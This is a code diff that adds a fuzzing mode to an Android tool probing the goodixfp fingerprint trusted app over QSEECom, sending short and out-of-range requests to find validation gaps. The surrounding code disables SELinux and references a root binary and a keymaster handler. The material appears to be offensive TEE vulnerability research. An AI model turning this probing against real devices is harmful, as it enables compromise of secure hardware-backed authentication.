@@ -65,6 +65,7 @@ static int g_fpc_var;
 static int g_fpc_mt;
 static int g_fpc_end;
 static int g_gx;
+static int g_gx_fuzz;
 static int g_net_fd = -1;
 static const char *g_seq;
 static const char *g_go_path = "/data/local/tmp/root_go";
@@ -3293,6 +3294,84 @@ static void gx_probe(FILE *o)
     QSEECom_shutdown_app(&h);
 }
 
+/* goodixfp length-gap campaign: short requests (4/5/8/0xc) to every
+ * non-blacklisted command 1..110 plus cmd39 index 0..6. Host-only; the
+ * dispatcher has no request-length validation and cmd39 lacks a lower
+ * index bound. Gated by --gx-fuzz. */
+static int gx_cmd_blacklisted(uint32_t c)
+{
+    switch (c) {
+    case 1: case 2: case 3: case 5: case 6: case 7: case 12: case 19:
+    case 21: case 23: case 24: case 25: case 34: case 36: case 39:
+    case 41: case 43: case 45: case 46: case 49: case 54: case 55:
+    case 56: case 57: case 61: case 63: case 88: case 102: case 103:
+    case 104: case 105: case 106: case 107: case 109: case 110:
+        return 1;
+    default:
+        return 0;
+    }
+}
+
+static void gx_fuzz_probe(FILE *o)
+{
+    char ln[256];
+    struct QSEECom_handle *h = NULL;
+    int sr = QSEECom_start_app(&h, "/firmware/image", "goodixfp", 0x2000);
+    snprintf(ln, sizeof(ln), "== gxf start rc=%d h=%p errno=%d\n", sr, (void *)h, errno);
+    fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+    if (sr != 0 || !h) return;
+    uint8_t *base = *(uint8_t **)h;
+    uint32_t blen = *(uint32_t *)((char *)h + 8);
+    snprintf(ln, sizeof(ln), "== gxf buf=%p len=%u\n", (void *)base, blen);
+    fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+    if (!base || blen < 0x1000) { QSEECom_shutdown_app(&h); return; }
+    {
+        uint8_t *rsp = base + 0x100;
+        static const uint32_t lens[] = { 4, 5, 8, 0xc };
+        int stop = 0;
+        for (uint32_t cmd = 1; cmd <= 110 && !stop; cmd++) {
+            if (gx_cmd_blacklisted(cmd)) continue;
+            for (size_t li = 0; li < sizeof(lens) / sizeof(lens[0]) && !stop; li++) {
+                memset(base, 0, 0x40);
+                ((uint32_t *)base)[0] = cmd;
+                memset(rsp, 0, 0x900);
+                rsp[0x800] = 0xff;
+                errno = 0; send_alarmed = 0; alarm(8);
+                int rc = QSEECom_send_cmd(h, base, lens[li], rsp, 0x900);
+                alarm(0);
+                uint32_t *rw = (uint32_t *)rsp;
+                snprintf(ln, sizeof(ln),
+                         "== gxf cmd=%u len=%u rc=%d%s st=%08x inb=%02x\n",
+                         cmd, lens[li], rc, send_alarmed ? " ALARM" : "",
+                         rw[0], rsp[0x800]);
+                fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+                if (send_alarmed || rc < 0) { stop = 1; }
+            }
+        }
+        if (stop) {
+            snprintf(ln, sizeof(ln), "== gxf STOP after a fault/timeout\n");
+            fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+        }
+        /* cmd39 lower-bound test: index 0..6 */
+        for (uint32_t idx = 0; idx <= 6; idx++) {
+            memset(base, 0, 0x40);
+            ((uint32_t *)base)[0] = 39;
+            ((uint32_t *)base)[1] = idx;
+            memset(rsp, 0, 0x900);
+            rsp[0x800] = 0xff;
+            errno = 0; send_alarmed = 0; alarm(8);
+            int rc = QSEECom_send_cmd(h, base, 0x10, rsp, 0x900);
+            alarm(0);
+            uint32_t *rw = (uint32_t *)rsp;
+            snprintf(ln, sizeof(ln), "== gxi idx=%u rc=%d%s st=%08x inb=%02x\n",
+                     idx, rc, send_alarmed ? " ALARM" : "", rw[0], rsp[0x800]);
+            fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+            if (send_alarmed || rc < 0) break;
+        }
+    }
+    QSEECom_shutdown_app(&h);
+}
+
 /* Legacy keymaster v0 (cmd 1..4 -> handler 0x1745c). The handler takes
  * (u32@+4, u32@+8) as the physical address and length of a registered
  * buffer. The userspace lib attaches to the already-loaded keymaster app
@@ -3874,6 +3953,7 @@ int main(int argc, char **argv) {
         else if (!strcmp(argv[i], "--fpc-multitouch")) g_fpc_mt = 1;
         else if (!strcmp(argv[i], "--fpc-end")) g_fpc_end = 1;
         else if (!strcmp(argv[i], "--gx")) g_gx = 1;
+        else if (!strcmp(argv[i], "--gx-fuzz")) g_gx_fuzz = 1;
         else if (!strcmp(argv[i], "--tries") && i + 1 < argc) g_tries = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--hog-mb") && i + 1 < argc) hog_mb = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--seq") && i + 1 < argc) g_seq = argv[++i];
@@ -3964,6 +4044,20 @@ int main(int argc, char **argv) {
     maybe_start_kmsg();
     if (g_km_inline || g_km_ion) ion_snapshot();
     setenforce0();
+
+    /* goodixfp length-gap campaign (short requests + cmd39 index). */
+    if (g_gx_fuzz) {
+        char fp[64];
+        snprintf(fp, sizeof(fp), "/data/local/tmp/fpc_enr_%d.txt", getpid());
+        FILE *fo = fopen(fp, "w");
+        if (!fo) return 1;
+        setvbuf(fo, NULL, _IONBF, 0);
+        fprintf(fo, "== gx-fuzz uid=%d pid=%d\n", getuid(), getpid());
+        gx_fuzz_probe(fo);
+        fclose(fo);
+        sync();
+        return 0;
+    }
 
     /* goodixfp safe probe session. */
     if (g_gx) {
